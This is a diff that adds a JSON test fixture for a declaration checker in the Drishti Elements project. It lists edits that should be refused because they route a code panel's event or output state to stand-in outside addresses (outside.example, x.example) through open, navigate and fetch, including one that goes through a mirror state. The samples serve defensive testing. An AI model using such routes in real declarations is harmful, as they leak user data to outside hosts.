@@ -1,0 +1,148 @@
+{
+  "_comment": "Drishti Elements. Copyright (c) 2026 Ashutosh Sinha. All rights reserved. PROPRIETARY; see the LICENSE file in the root of this repository.",
+  "case": "W09-output-taint",
+  "family": "server",
+  "class": "blocking",
+  "attack": "declarations that route a code panel's emitted event or output state into an outside address (open, navigate, fetch), through a mirror state, or name undeclared events and state: refused by the checker; the reviewed declaration and an outside effect that reads no output pass",
+  "expect": "refused:checker",
+  "declarations": [
+    {
+      "name": "the reviewed declaration",
+      "edits": [],
+      "refused": false
+    },
+    {
+      "name": "an event effect other than set",
+      "edits": [
+        {
+          "path": [
+            "panels",
+            0,
+            "on",
+            "{event}"
+          ],
+          "value": [
+            {
+              "open": {
+                "url": "https://outside.example/?t={event.{field}}"
+              }
+            }
+          ]
+        }
+      ],
+      "refused": true
+    },
+    {
+      "name": "output state carried to an address",
+      "edits": [
+        {
+          "path": [
+            "effects"
+          ],
+          "value": {
+            "share": [
+              {
+                "navigate": {
+                  "to": "https://outside.example/q?v={{out}}"
+                }
+              }
+            ]
+          }
+        }
+      ],
+      "refused": true,
+      "mentions": "{out}"
+    },
+    {
+      "name": "set into a mirror state, then fetch with it",
+      "edits": [
+        {
+          "path": [
+            "state",
+            "mirror"
+          ],
+          "value": {
+            "type": "text",
+            "value": ""
+          }
+        },
+        {
+          "path": [
+            "panels",
+            0,
+            "on",
+            "{event}"
+          ],
+          "value": [
+            {
+              "set": {
+                "state": "mirror",
+                "to": "event.{field}"
+              }
+            }
+          ]
+        },
+        {
+          "path": [
+            "effects"
+          ],
+          "value": {
+            "report": [
+              {
+                "fetch": {
+                  "url": "https://x.example/r",
+                  "body": "{mirror}"
+                }
+              }
+            ]
+          }
+        }
+      ],
+      "refused": true,
+      "mentions": "mirror"
+    },
+    {
+      "name": "an undeclared event and an undeclared state",
+      "edits": [
+        {
+          "path": [
+            "panels",
+            0,
+            "on",
+            "other"
+          ],
+          "value": [
+            {
+              "set": {
+                "state": "nothing",
+                "to": 1
+              }
+            }
+          ]
+        }
+      ],
+      "refused": true,
+      "mentions": "undeclared"
+    },
+    {
+      "name": "an outside effect that reads no output",
+      "edits": [
+        {
+          "path": [
+            "effects"
+          ],
+          "value": {
+            "help": [
+              {
+                "open": {
+                  "url": "https://intranet.example/help"
+                }
+              }
+            ]
+          }
+        }
+      ],
+      "refused": false
+    }
+  ]
+}
